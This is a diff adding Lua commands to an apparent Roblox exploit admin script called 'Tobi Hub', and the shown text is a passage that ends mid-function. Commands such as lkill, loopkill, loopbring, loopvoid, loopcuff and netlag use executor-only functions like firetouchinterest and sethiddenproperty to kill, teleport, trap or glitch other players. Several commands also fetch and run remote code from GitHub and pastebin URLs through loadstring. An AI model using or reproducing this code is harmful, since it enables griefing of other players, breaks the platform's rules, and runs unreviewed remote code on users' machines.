+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(1.4)
+ respawn()
+ until loopvoid == false
+		 end)
+ 
+		 cmd.add({"lvoid", "legvoid"}, {"lvoid <player> (legvoid)", "Leg resize void"}, function(...)
+				 Target = (...)
+				 Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-633,0)
+									 loadstring(game:HttpGet('https://raw.githubusercontent.com/DigitalityScripts/roblox-scripts/main/Leg%20Resize'))()
+						 local Character = Player.Character
+						 local PlayerGui = Player:waitForChild("PlayerGui")
+						 local Backpack = Player:waitForChild("Backpack")
+						 local Humanoid = Character and Character:FindFirstChildWhichIsA("Humanoid") or false
+						 local RootPart = Character and Humanoid and Humanoid.RootPart or false
+						 local RightArm = Character and Character:FindFirstChild("Right Arm") or Character:FindFirstChild("RightHand")
+						 if not Humanoid or not RootPart or not RightArm then
+							 return
+						 end
+						 
+						 Humanoid:UnequipTools()
+						 local MainTool = Backpack:FindFirstChildWhichIsA("Tool") or false
+						 if not MainTool or not MainTool:FindFirstChild("Handle") then
+							 return
+						 end
+						 
+						 local TPlayer = getPlr(Target)
+						 local TCharacter = TPlayer and TPlayer.Character
+						 
+						 local THumanoid = TCharacter and TCharacter:FindFirstChildWhichIsA("Humanoid") or false
+						 local TRootPart = TCharacter and THumanoid and THumanoid.RootPart or false
+						 if not THumanoid or not TRootPart then
+							 return
+						 end
+						 
+						 Character.Humanoid.Name = "DAttach"
+						 local l = Character["DAttach"]:Clone()
+						 l.Parent = Character
+						 l.Name = "Humanoid"
+						 wait()
+						 Character["DAttach"]:Destroy()
+						 game.Workspace.CurrentCamera.CameraSubject = Character
+						 Character.Animate.Disabled = true
+						 wait()
+						 Character.Animate.Disabled = false
+						 Character.Humanoid:EquipTool(MainTool)
+						 wait()
+						 CF = Player.Character.PrimaryPart.CFrame
+						 XC = TCharacter.HumanoidRootPart.CFrame.X
+						 ZC = TCharacter.HumanoidRootPart.CFrame.Z
+						 if firetouchinterest then
+							 local flag = false
+							 task.defer(function()
+								 MainTool.Handle.AncestryChanged:wait()
+								 flag = true
+							 end)
+							 end
+							 repeat
+								 firetouchinterest(MainTool.Handle, TRootPart, 0)
+								 firetouchinterest(MainTool.Handle, TRootPart, 1)
+								 wait()
+							 until flag
+						 Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+	 wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+						 wait(2)
+						 respawn()
+		 end)
+ 
+		 cmd.add({"lbring", "legbring"}, {"lbring <player> (legbring)", "Leg resize bring"}, function(...)
+			 Target = (...)
+ 
+			 if Target == "all" or Target == "others" then
+									 loadstring(game:HttpGet('https://raw.githubusercontent.com/DigitalityScripts/roblox-scripts/main/Leg%20Resize'))()
+ print("Patched")
+			 else
+					 loadstring(game:HttpGet('https://raw.githubusercontent.com/DigitalityScripts/roblox-scripts/main/Leg%20Resize'))()
+			 game.Players.LocalPlayer.Character.HumanoidRootPart.Anchored = true
+						 local Character = Player.Character        
+						 local PlayerGui = Player:waitForChild("PlayerGui")
+						 local Backpack = Player:waitForChild("Backpack")
+						 local Humanoid = Character and Character:FindFirstChildWhichIsA("Humanoid") or false
+						 local RootPart = Character and Humanoid and Humanoid.RootPart or false
+						 local RightArm = Character and Character:FindFirstChild("Right Arm") or Character:FindFirstChild("RightHand")
+						 if not Humanoid or not RootPart or not RightArm then
+							 return
+						 end
+						 Humanoid:UnequipTools()
+						 local MainTool = Backpack:FindFirstChildWhichIsA("Tool") or false
+						 if not MainTool or not MainTool:FindFirstChild("Handle") then
+							 return
+						 end
+						 local TPlayer = getPlr(Target)
+						 local TCharacter = TPlayer and TPlayer.Character
+						 local THumanoid = TCharacter and TCharacter:FindFirstChildWhichIsA("Humanoid") or false
+						 local TRootPart = TCharacter and THumanoid and THumanoid.RootPart or false
+						 if not THumanoid or not TRootPart then
+							 return
+						 end
+						 Character.Humanoid.Name = "DAttach"
+						 local l = Character["DAttach"]:Clone()
+						 l.Parent = Character
+						 l.Name = "Humanoid"
+						 wait()
+						 Character["DAttach"]:Destroy()
+						 game.Workspace.CurrentCamera.CameraSubject = Character
+						 Character.Animate.Disabled = true
+						 wait()
+						 Character.Animate.Disabled = false
+						 Character.Humanoid:EquipTool(MainTool)
+						 wait()
+						 CF = Player.Character.PrimaryPart.CFrame
+						 if firetouchinterest then
+							 local flag = false
+							 task.defer(function()
+								 MainTool.Handle.AncestryChanged:wait()
+								 flag = true
+							 end)
+							 repeat
+								 firetouchinterest(MainTool.Handle, TRootPart, 0)
+								 firetouchinterest(MainTool.Handle, TRootPart, 1)
+								 wait()
+								 Player.Character.HumanoidRootPart.CFrame = CF
+							 until flag
+							 wait()
+						 end
+						 wait(2)
+			 respawn()
+						 end
+		 end)
+ 
+		 cmd.add({"lkill", "legkill"}, {"lkill <player> (legkill)", "Leg resize kill"}, function(...)
+			 Target = (...)
+ 
+			 if Target == "all" or Target == "others" then
+									 loadstring(game:HttpGet('https://raw.githubusercontent.com/DigitalityScripts/roblox-scripts/main/Leg%20Resize'))()
+				 print("Patched")
+			 else
+					 loadstring(game:HttpGet('https://raw.githubusercontent.com/DigitalityScripts/roblox-scripts/main/Leg%20Resize'))()
+			 local function Kill()
+						 if not getPlr(Target) then
+						 end
+						 
+						 repeat game:FindService("RunService").Heartbeat:wait() until getPlr(Target).Character and getPlr(Target).Character:FindFirstChildOfClass("Humanoid") and getPlr(Target).Character:FindFirstChildOfClass("Humanoid").Health > 0
+						 local Character
+						 local Humanoid
+						 local RootPart
+						 local Tool
+						 local Handle
+						 
+						 local TPlayer = getPlr(Target)
+						 local TCharacter = TPlayer.Character
+						 local THumanoid
+						 local TRootPart
+						 
+						 if Player.Character and Player.Character and Player.Character.Name == Player.Name then
+							 Character = Player.Character
+						 else
+						 end
+						 if Character:FindFirstChildOfClass("Humanoid") then
+							 Humanoid = Character:FindFirstChildOfClass("Humanoid")
+						 else
+						 end
+						 if Humanoid and Humanoid.RootPart then
+							 RootPart = Humanoid.RootPart
+						 else
+						 end
+						 if Character:FindFirstChildOfClass("Tool") then
+							 Tool = Character:FindFirstChildOfClass("Tool")
+						 elseif Player.Backpack:FindFirstChildOfClass("Tool") and Humanoid then
+							 Tool = Player.Backpack:FindFirstChildOfClass("Tool")
+							 Humanoid:EquipTool(Player.Backpack:FindFirstChildOfClass("Tool"))
+						 else
+						 end
+						 if Tool and Tool:FindFirstChild("Handle") then
+							 Handle = Tool.Handle
+						 else
+						 end
+						 
+						 --Target
+						 if TCharacter:FindFirstChildOfClass("Humanoid") then
+							 THumanoid = TCharacter:FindFirstChildOfClass("Humanoid")
+						 else
+							 return Message("Error",">   Missing Target Humanoid")
+						 end
+						 if THumanoid.RootPart then
+							 TRootPart = THumanoid.RootPart
+						 else
+							 return Message("Error",">   Missing Target RootPart")
+						 end
+						 
+						 if THumanoid.Sit then
+							 return Message("Error",">   Target is seated")
+						 end
+						 
+						 local OldCFrame = RootPart.CFrame
+						 
+						 Humanoid:Destroy()
+						 local NewHumanoid = Humanoid:Clone()
+						 NewHumanoid.Parent = Character
+						 NewHumanoid:UnequipTools()
+						 NewHumanoid:EquipTool(Tool)
+						 Tool.Parent = workspace
+					 
+						 local Timer = os.time()
+					 
+						 repeat
+							 if (TRootPart.CFrame.p - RootPart.CFrame.p).Magnitude < 500 then
+								 Tool.Grip = CFrame.new()
+								 Tool.Grip = Handle.CFrame:ToObjectSpace(TRootPart.CFrame):Inverse()
+							 end
+							 firetouchinterest(Handle,TRootPart,0)
+							 firetouchinterest(Handle,TRootPart,1)
+							 game:FindService("RunService").Heartbeat:wait()
+						 until Tool.Parent ~= Character or not TPlayer or not TRootPart or THumanoid.Health <= 0 or os.time() > Timer + .20
+						 Player.Character = nil
+						 NewHumanoid.Health = 0
+						 player.CharacterAdded:wait(1)
+						 repeat game:FindService("RunService").Heartbeat:wait() until Player.Character:FindFirstChild("HumanoidRootPart")
+						 Player.Character.HumanoidRootPart.CFrame = OldCFrame
+			 end
+				   
+					 if not LoopKill then
+						 Kill()
+					 else
+						 while LoopKill do
+							 Kill()
+						 end
+					 end
+					  end
+		 end)
+ 
+ 
+ cmd.add({"loopvoid", "loopv"}, {"loopvoid <player> (loopv)", "Voids the player"}, function(...)
+	 Target = (...)
+	 
+		 Loopvoid = true
+ 
+	 repeat wait()
+				 local Character = Player.Character
+ local PlayerGui = Player:waitForChild("PlayerGui")
+ local Backpack = Player:waitForChild("Backpack")
+ local Humanoid = Character and Character:FindFirstChildWhichIsA("Humanoid") or false
+ local RootPart = Character and Humanoid and Humanoid.RootPart or false
+ local RightArm = Character and Character:FindFirstChild("Right Arm") or Character:FindFirstChild("RightHand")
+ if not Humanoid or not RootPart or not RightArm then
+ return
+ end
+ 
+ Humanoid:UnequipTools()
+ local MainTool = Backpack:FindFirstChildWhichIsA("Tool") or false
+ if not MainTool or not MainTool:FindFirstChild("Handle") then
+ return
+ end
+ 
+ local TPlayer = getPlr(Target)
+ local TCharacter = TPlayer and TPlayer.Character
+ 
+ local THumanoid = TCharacter and TCharacter:FindFirstChildWhichIsA("Humanoid") or false
+ local TRootPart = TCharacter and THumanoid and THumanoid.RootPart or false
+ if not THumanoid or not TRootPart then
+ return
+ end
+ 
+ Character.Humanoid.Name = "DAttach"
+ local l = Character["DAttach"]:Clone()
+ l.Parent = Character
+ l.Name = "Humanoid"
+ wait()
+ Character["DAttach"]:Destroy()
+ game.Workspace.CurrentCamera.CameraSubject = Character
+ Character.Animate.Disabled = true
+ wait()
+ Character.Animate.Disabled = false
+ Character.Humanoid:EquipTool(MainTool)
+ wait()
+ CF = Player.Character.PrimaryPart.CFrame
+ XC = TCharacter.HumanoidRootPart.CFrame.X
+ ZC = TCharacter.HumanoidRootPart.CFrame.Z
+ if firetouchinterest then
+ local flag = false
+ task.defer(function()
+	 MainTool.Handle.AncestryChanged:wait()
+	 flag = true
+ end)
+ repeat
+	 firetouchinterest(MainTool.Handle, TRootPart, 0)
+	 firetouchinterest(MainTool.Handle, TRootPart, 1)
+	 wait()
+	 Player.Character.HumanoidRootPart.CFrame = CFrame.new(XC,-99,ZC)
+ until flag
+ wait(0.2)
+ Player.Character.HumanoidRootPart.CFrame = CFrame.new(0,-1000,0)
+ end
+ wait(2)
+ respawn()
+ until Loopvoid == false
+ end)
+ 
+ cmd.add({"loopbring"}, {"loopbring <player>", "Loopbrings a player"}, function(...)
+ 
+	 local Username = (...)
+ 
+	 if Username == "all" or Username == "others" then
+		 Loopbring = true
+		 repeat wait()
+			 wait(0.3)
+		 print("Patched")
+		 until Loopbring == false
+ else
+	 Loopbring = true
+	 repeat wait()
+		 wait(0.15)
+		 local Target = Username
+		 local Character = Player.Character        
+		 local PlayerGui = Player:waitForChild("PlayerGui")
+		 local Backpack = Player:waitForChild("Backpack")
+		 local Humanoid = Character and Character:FindFirstChildWhichIsA("Humanoid") or false
+		 local RootPart = Character and Humanoid and Humanoid.RootPart or false
+		 local RightArm = Character and Character:FindFirstChild("Right Arm") or Character:FindFirstChild("RightHand")
+		 if not Humanoid or not RootPart or not RightArm then
+			 return
+		 end
+		 Humanoid:UnequipTools()
+		 local MainTool = Backpack:FindFirstChildWhichIsA("Tool") or false
+		 if not MainTool or not MainTool:FindFirstChild("Handle") then
+			 return
+		 end
+		 local TPlayer = getPlr(Target)
+		 local TCharacter = TPlayer and TPlayer.Character
+		 local THumanoid = TCharacter and TCharacter:FindFirstChildWhichIsA("Humanoid") or false
+		 local TRootPart = TCharacter and THumanoid and THumanoid.RootPart or false
+		 if not THumanoid or not TRootPart then
+			 return
+		 end
+		 Character.Humanoid.Name = "DAttach"
+		 local l = Character["DAttach"]:Clone()
+		 l.Parent = Character
+		 l.Name = "Humanoid"
+		 wait()
+		 Character["DAttach"]:Destroy()
+		 game.Workspace.CurrentCamera.CameraSubject = Character
+		 Character.Animate.Disabled = true
+		 wait()
+		 Character.Animate.Disabled = false
+		 Character.Humanoid:EquipTool(MainTool)
+		 wait()
+		 CF = Player.Character.PrimaryPart.CFrame
+		 if firetouchinterest then
+			 local flag = false
+			 task.defer(function()
+				 MainTool.Handle.AncestryChanged:wait()
+				 flag = true
+			 end)
+			 repeat
+				 firetouchinterest(MainTool.Handle, TRootPart, 0)
+				 firetouchinterest(MainTool.Handle, TRootPart, 1)
+				 wait()
+				 Player.Character.HumanoidRootPart.CFrame = CF
+			 until flag
+		 else
+			 Player.Character.HumanoidRootPart.CFrame =
+			 TCharacter.HumanoidRootPart.CFrame
+			 wait()
+			 Player.Character.HumanoidRootPart.CFrame =
+			 TCharacter.HumanoidRootPart.CFrame
+			 wait()
+			 Player.Character.HumanoidRootPart.CFrame = CF
+			 wait()
+		 end
+		 wait(.3)
+		 Player.Character:SetPrimaryPartCFrame(CF)
+		 if Humanoid.RigType == Enum.HumanoidRigType.R6 then
+			 Character["Right Arm"].RightGrip:Destroy()
+		 else
+			 Character["RightHand"].RightGrip:Destroy()
+			 Character["RightHand"].RightGripAttachment:Destroy()
+		 end
+			 
+		 wait(4)
+	CF = Player.Character.HumanoidRootPart.CFrame
+			 player.CharacterAdded:wait(1):waitForChild("HumanoidRootPart").CFrame = CF
+						 wait(2)
+ until Loopbring == false
+ end
+ end)
+ 
+ cmd.add({"unloopbring"}, {"unloopbring", "Stops loopbringing a player"}, function()
+ Loopbring = false
+ end)
+ 
+	 cmd.add({"unloopvoid", "loopv"}, {"unloopvoid (unloopv)", "Unloopingly voiding a player"}, function()
+		 Loopvoid = false
+	 end)
+ 
+	 cmd.add({"looptornado"}, {"looptornado <player>", "Loop tornados a player endlessly"}, function(...)
+		 Username = (...)
+		 Looptornado = true
+		 repeat wait()
+ local target = getPlr(Username)
+ local THumanoidPart
+ local plrtorso
+ local TargetCharacter = target.Character
+	if TargetCharacter:FindFirstChild("Torso") then
+			plrtorso = TargetCharacter.Torso
+		elseif TargetCharacter:FindFirstChild("UpperTorso") then
+			plrtorso = TargetCharacter.UpperTorso
+		end
+		 local old = getChar().HumanoidRootPart.CFrame
+		 local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+		 if target == nil or tool == nil then return end
+		 local attWeld = attachTool(tool,CFrame.new(0,0,0))
+		 attachTool(tool,CFrame.new(0,0,0.2) * CFrame.Angles(math.rad(-90),0,0))
+		 tool.Grip = plrtorso.CFrame
+		 wait(0.07)
+ tool.Grip = CFrame.new(0, -7, -3)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,0)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,1)
+		 local Spin = Instance.new("BodyAngularVelocity")
+	 Spin.Name = "Spinning"
+	 Spin.Parent = getRoot(game.Players.LocalPlayer.Character)
+	 Spin.MaxTorque = Vector3.new(0, math.huge, 0)
+	 Spin.AngularVelocity = Vector3.new(0,40,0)
+		 until Looptornado == false
+	 end)
+ 
+		 cmd.add({"unlooptornado"}, {"unlooptornado", "Unloop tornadoes a player endlessly"}, function()
+ Looptornado = false
+		 end)
+ 
+			 cmd.add({"loopcuff", "loopjail"}, {"loopcuff <player> (loopjail)", "Loop cuffs a player endlessly"}, function(...)
+				 Username = (...)
+				 Loopcuff = true
+				 repeat wait()
+					 wait(0.15)
+ local target = getPlr(Username)
+ local THumanoidPart
+ local plrtorso
+ local TargetCharacter = target.Character
+	if TargetCharacter:FindFirstChild("Torso") then
+			plrtorso = TargetCharacter.Torso
+		elseif TargetCharacter:FindFirstChild("UpperTorso") then
+			plrtorso = TargetCharacter.UpperTorso
+		end
+		 local old = getChar().HumanoidRootPart.CFrame
+		 local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+		 if target == nil or tool == nil then return end
+		 local attWeld = attachTool(tool,CFrame.new(0,0,0))
+		 attachTool(tool,CFrame.new(0,0,0.2) * CFrame.Angles(math.rad(-90),0,0))
+		 tool.Grip = plrtorso.CFrame
+		 wait(0.07)
+ tool.Grip = CFrame.new(0, -7, -3)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,0)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,1)
+				 until Loopcuff == false
+			 end)
+ 
+				 cmd.add({"unloopcuff", "unloopjail"}, {"unloopcuff <player> (unloopjail)", "Unloop cuffs a player endlessly"}, function(...)
+ Loopcuff = false
+				 end)
+ 
+					 cmd.add({"loopstand"}, {"loopstand <player>", "Loop stands a player endlessly"}, function(...)
+						 Username = (...)
+						 Loopstand = true
+						 repeat wait()
+							 wait(0.15)
+ 
+ local target = getPlr(Username)
+ local THumanoidPart
+ local plrtorso
+ local TargetCharacter = target.Character
+	if TargetCharacter:FindFirstChild("Torso") then
+			plrtorso = TargetCharacter.Torso
+		elseif TargetCharacter:FindFirstChild("UpperTorso") then
+			plrtorso = TargetCharacter.UpperTorso
+		end
+		 local old = getChar().HumanoidRootPart.CFrame
+		 local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+		 if target == nil or tool == nil then return end
+		 local attWeld = attachTool(tool,CFrame.new(0,0,0))
+		 attachTool(tool,CFrame.new(0,0,0.2) * CFrame.Angles(math.rad(-90),0,0))
+			tool.Grip = plrtorso.CFrame
+	 wait(0.07)
+		 tool.Grip = CFrame.new(0, 3, -1) 
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,0)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,1)
+	  wait(1.3)
+						 until Loopstand == false
+					 end)
+ 
+						 cmd.add({"unloopstand"}, {"unloopstand", "Unloop stands a player endlessly"}, function(...)
+							 Loopstand = false
+						 end)
+ 
+	 cmd.add({"loopbanish", "looppunish", "loopjail"}, {"loopbanish <player> (loopbanish, loopjail)", "Banishes a player endlessly"}, function(...)
+		 Username = (...)
+		 Loopbanish = true
+		 repeat wait()
+			 user = getPlr(Username)
+			 plr = user.name
+			 Target = plr
+			 Player.Character.Humanoid.Name = 1
+			 local l = Player.Character["1"]:Clone()
+			 l.Parent = Player.Character
+			 l.Name = "Humanoid"
+			 task.wait()
+			 Player.Character["1"]:Destroy()
+			 game.Workspace.CurrentCamera.CameraSubject = Player.Character
+			 Player.Character.Animate.Disabled = true
+			 task.wait()
+			 Player.Character.Animate.Disabled = false
+			 for i, v in pairs(game:FindService "Players".LocalPlayer.Backpack:GetChildren()) do
+				 Player.Character.Humanoid:EquipTool(v)
+			 end
+			 task.wait()
+			 Player.Character.HumanoidRootPart.CFrame = Players[Target].Character.HumanoidRootPart.CFrame
+			 task.wait()
+			 Player.Character.HumanoidRootPart.CFrame = Players[Target].Character.HumanoidRootPart.CFrame
+			 task.wait(0.7)
+			 Player.Character.HumanoidRootPart.CFrame = CFrame.new(Vector3.new(-100000, 1000000000000000000000, -100000))
+			 task.wait()
+			 task.wait(4)
+			 game.Players.LocalPlayer.Character.Humanoid.Health = 0
+			 until Loopbanish == false
+	 end)
+ 
+	 cmd.add({"unloopbanish", "unloopjail", "unlooppunish"}, {"unloopbanish (unloopjail, unlooppunish)", "Stops loopingly punishing a player"}, function()
+		 Loopbanish = false
+	 end)
+ 
+	 cmd.add({"unloopfling"}, {"unloopfling", "Stops loop flinging a player"}, function(...)
+ Loopvoid = false
+	 end)
+ 
+		 cmd.add({"loopkill"}, {"loopkill <player>", "Loop kills a player"}, function(...)
+ local Username = (...)
+ 
+ if Username == "all" or Username == "others" then
+	 Loopkill = true
+	 repeat wait()
+   local player_table = game:GetService('Players'):GetPlayers()
+		 local toolsInBackpack = 0
+		 local toolsEquipped = 0
+		 local players = {}
+		 local tools = {}
+		 
+		 for i,v in pairs(game.Players.LocalPlayer.Backpack:GetChildren()) do
+				 toolsInBackpack = toolsInBackpack + 1
+		 end
+		 for i,v in pairs(game.Players.LocalPlayer.Character:GetChildren()) do
+				 if v.ClassName == "Tool" then
+						 toolsEquipped = toolsEquipped + 1
+				 end
+		 end
+		 local total_tools = toolsInBackpack + toolsEquipped
+		 print(#player_table.." players")
+		 
+				 for i,v in next, player_table do
+						 if v.Character.Humanoid.Sit ~= true and v ~= game:GetService('Players').LocalPlayer and v.Character.Humanoid.Health ~= 0 then
+								 table.insert(players, v)
+						 end
+				 end 
+		 
+				 local newHum = game.Players.LocalPlayer.Character.Humanoid:Clone()
+				 newHum.Parent = game.Players.LocalPlayer.Character
+				 game.Players.LocalPlayer.Character.Humanoid:Destroy()
+				 newHum:ChangeState(15)
+				 for i,v in next, game.Players.LocalPlayer.Backpack:GetChildren() do
+						 if v:IsA'Tool' then
+								 v.Parent = game.Players.LocalPlayer.Character
+						 end
+				 end
+				 wait(.1)
+				 for i,v in next, game.Players.LocalPlayer.Character:GetChildren() do
+						 if v:IsA'Tool' then
+								 table.insert(tools, v)
+						 end
+				 end
+				 local currentTargets = {}
+				 for i, tool in next, tools do
+						 tool.Handle.Massless = true
+						 tool.Grip = CFrame.new()
+						 tool.Grip = tool.Handle.CFrame:ToObjectSpace(players[i].Character.Head.CFrame):Inverse()
+				 end
+				 local players = {}
+						 plr.CharacterAdded:Wait()
+		 getChar():WaitForChild("HumanoidRootPart").CFrame = old
+	 wait(1)
+				 until Loopkill == false
+ else
+ 
+			 Loopkill = true
+			 repeat wait()
+				 local function Kill()
+					 if not getPlr(Username) then
+					 end
+					 
+					 repeat game:FindService("RunService").Heartbeat:wait() until getPlr(Username).Character and getPlr(Username).Character:FindFirstChildOfClass("Humanoid") and getPlr(Username).Character:FindFirstChildOfClass("Humanoid").Health > 0
+					 local Character
+					 local Humanoid
+					 local RootPart
+					 local Tool
+					 local Handle
+					 
+					 local TPlayer = getPlr(Username)
+					 local TCharacter = TPlayer.Character
+					 local THumanoid
+					 local TRootPart
+					 
+					 if Player.Character and Player.Character and Player.Character.Name == Player.Name then
+						 Character = Player.Character
+					 else
+					 end
+					 if Character:FindFirstChildOfClass("Humanoid") then
+						 Humanoid = Character:FindFirstChildOfClass("Humanoid")
+					 else
+					 end
+					 if Humanoid and Humanoid.RootPart then
+						 RootPart = Humanoid.RootPart
+					 else
+					 end
+					 if Character:FindFirstChildOfClass("Tool") then
+						 Tool = Character:FindFirstChildOfClass("Tool")
+					 elseif Player.Backpack:FindFirstChildOfClass("Tool") and Humanoid then
+						 Tool = Player.Backpack:FindFirstChildOfClass("Tool")
+						 Humanoid:EquipTool(Player.Backpack:FindFirstChildOfClass("Tool"))
+					 else
+					 end
+					 if Tool and Tool:FindFirstChild("Handle") then
+						 Handle = Tool.Handle
+					 else
+					 end
+					 
+					 --Target
+					 if TCharacter:FindFirstChildOfClass("Humanoid") then
+						 THumanoid = TCharacter:FindFirstChildOfClass("Humanoid")
+					 else
+										 end
+					 if THumanoid.RootPart then
+						 TRootPart = THumanoid.RootPart
+					 else
+					 end
+					 
+					 if THumanoid.Sit then
+					 end
+					 
+					 local OldCFrame = RootPart.CFrame
+					 
+					 Humanoid:Destroy()
+					 local NewHumanoid = Humanoid:Clone()
+					 NewHumanoid.Parent = Character
+					 NewHumanoid:UnequipTools()
+					 NewHumanoid:EquipTool(Tool)
+					 Tool.Parent = workspace
+				 
+					 local Timer = os.time()
+				 
+					 repeat
+						 if (TRootPart.CFrame.p - RootPart.CFrame.p).Magnitude < 500 then
+							 Tool.Grip = CFrame.new()
+							 Tool.Grip = Handle.CFrame:ToObjectSpace(TRootPart.CFrame):Inverse()
+						 end
+						 firetouchinterest(Handle,TRootPart,0)
+						 firetouchinterest(Handle,TRootPart,1)
+						 game:FindService("RunService").Heartbeat:wait()
+					 until Tool.Parent ~= Character or not TPlayer or not TRootPart or THumanoid.Health <= 0 or os.time() > Timer + .20
+					 Player.Character = nil
+					 NewHumanoid.Health = 0
+					 player.CharacterAdded:wait(1)
+					 repeat game:FindService("RunService").Heartbeat:wait() until Player.Character:FindFirstChild("HumanoidRootPart")
+					 Player.Character.HumanoidRootPart.CFrame = OldCFrame
+		 end
+			   
+				 if not LoopKill then
+					 Kill()
+				 else
+					 while LoopKill do
+						 Kill()
+					 end
+				 end
+			 until Loopkill == false
+		 end
+		 end)
+ 
+			 cmd.add({"unloopkill"}, {"unloopkill", "Stops loop killing a player"}, function()
+				 Loopkill = false
+			 end)
+ 
+ local netlagtab = {}
+ 
+			 cmd.add({"netlag"}, {"netlag <player>", "If the person is using netless, or any reanimation it glitches them"}, function(...)
+			 Username = (...)
+ target = getPlr(Username)
+ 
+  table.insert(netlagtab, game:GetService("RunService").Heartbeat:Connect(function()
+		 for i,v in pairs(target.Character:GetDescendants()) do
+			 if v:IsA("BasePart") then
+				 sethiddenproperty(v, "NetworkIsSleeping", true)
+			 end
+		 end
+	 end))
+			 end)
+ 
+				 cmd.add({"unnetlag"}, {"unnetlag", "Stops netlegging"}, function()
+					for i,v in pairs(netlagtab) do
+		 v:Disconnect()
+	 end
+				 end)
+ 
+				 cmd.add({"noprompt", "nopurchaseprompts"}, {"noprompt (nopurchaseprompts)", "remove the stupid purchase prompt"}, function()
+					 
+					 
+					 
+					 wait();
+					 
+					 Notify({
+					 Description = "Purchase prompts have been disabled";
+					 Title = "Tobi Hub";
+					 Duration = 5;
+					 
+					 });
+					 game.CoreGui.PurchasePrompt.Enabled = false
+				 end)
+ 
+				 cmd.add({"prompt", "purchaseprompts"}, {"prompt (purchaseprompts)", "allows the stupid purchase prompt"}, function()
+					 
+					 
+					 
+					 wait();
+					 
+					 Notify({
+					 Description = "Purchase prompts have been enabled";
+					 Title = "Tobi Hub";
+					 Duration = 5;
+					 
+					 });
+					 game.CoreGui.PurchasePrompt.Enabled = true
+				 end)
+				 
+								 cmd.add({"nameless"}, {"nameless", "Makes your hats visible but not your name or your body"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/nameless"))()
+ end)
+ 
+ 
+				 cmd.add({"wallwalk"}, {"wallwalk", "Makes you walk on walls"}, function()
+ loadstring(game:HttpGet("https://pastebin.com/raw/s4FjP97j"))()
+ end)
+ 
+ cmd.add({"size"}, {"size", "Makes you big"}, function()
+	 local LocalPlayer = game:GetService("Players").LocalPlayer
+ local Character = LocalPlayer.Character
+ local Humanoid = Character:FindFirstChildOfClass("Humanoid")
+ 
+ function rm()
+	 for i,v in pairs(Character:GetDescendants()) do
+		 if v:IsA("BasePart") then
+			 if v.Name == "Handle" or v.Name == "Head" then
+				 if Character.Head:FindFirstChild("OriginalSize") then
+					 Character.Head.OriginalSize:Destroy()
+				 end
+			 else
+				 for i,cav in pairs(v:GetDescendants()) do
+					 if cav:IsA("Attachment") then
+						 if cav:FindFirstChild("OriginalPosition") then
+							 cav.OriginalPosition:Destroy()  
+						 end
+					 end
+				 end
+				 v:FindFirstChild("OriginalSize"):Destroy()
+				 if v:FindFirstChild("AvatarPartScaleType") then
+					 v:FindFirstChild("AvatarPartScaleType"):Destroy()
+				 end
+			 end
+		 end
+	 end
+ end
+	 rm()
+ wait(0.5)
+ Humanoid:FindFirstChild("BodyProportionScale"):Destroy()
+ wait(1)
+ 
+ rm()
+ wait(0.5)
+ Humanoid:FindFirstChild("BodyHeightScale"):Destroy()
+ wait(1)
+ 
+ rm()
+ wait(0.5)
+ Humanoid:FindFirstChild("BodyWidthScale"):Destroy()
+ wait(1)
+ 
+ rm()
+ wait(0.5)
+ Humanoid:FindFirstChild("BodyDepthScale"):Destroy()
+ wait(1)
+ 
+ rm()
+ wait(0.5)
+ Humanoid:FindFirstChild("HeadScale"):Destroy()
+ wait(1)
+ end)
+ 
+ cmd.add({"holdparts", "hp", "grabparts"}, {"holdparts (hpr, grabparts)", "Holds any unanchored part press ctrl + click"}, function()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Hold parts loaded, ctrl + click on a part";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+	  -- made by joshclark756#7155
+ local mouse = game.Players.LocalPlayer:GetMouse()
+ local uis = game:GetService("UserInputService")
+ 
+ -- Connect
+ mouse.Button1Down:Connect(function()
+	-- Check for Target & Left Shift
+	if mouse.Target and uis:IsKeyDown(Enum.KeyCode.LeftControl) then
+ local npc = mouse.target
+ local PlayerCharacter = game:GetService("Players").LocalPlayer.Character
+ local PlayerRootPart = PlayerCharacter.HumanoidRootPart
+ local A0 = Instance.new("Attachment")
+ local AP = Instance.new("AlignPosition")
+ local AO = Instance.new("AlignOrientation")
+ local A1 = Instance.new("Attachment")
+ for _, v in pairs(npc:GetDescendants()) do
+ if v:IsA("BasePart") and v.Name ~= "HumanoidRootPart" then
+ game:GetService("RunService").Stepped:Connect(function()
+ v.CanCollide = false
+ end)
+ end
+ end
+ 
+ for _, v in pairs(PlayerCharacter:GetDescendants()) do
+ if v:IsA("BasePart") then
+ if v.Name == "HumanoidRootPart" or v.Name == "UpperTorso" or v.Name == "Head" then
+ end
+ end
+ end
+ PlayerRootPart.Position = PlayerRootPart.Position+Vector3.new(0, 0, 0)
+ A0.Parent = npc
+ AP.Parent = npc
+ AO.Parent = npc
+ AP.Responsiveness = 200
+ AP.MaxForce = math.huge
+ AO.MaxTorque = math.huge
+ AO.Responsiveness = 200
+ AP.Attachment0 = A0
+ AP.Attachment1 = A1
+ AO.Attachment1 =  A1
+ AO.Attachment0 = A0
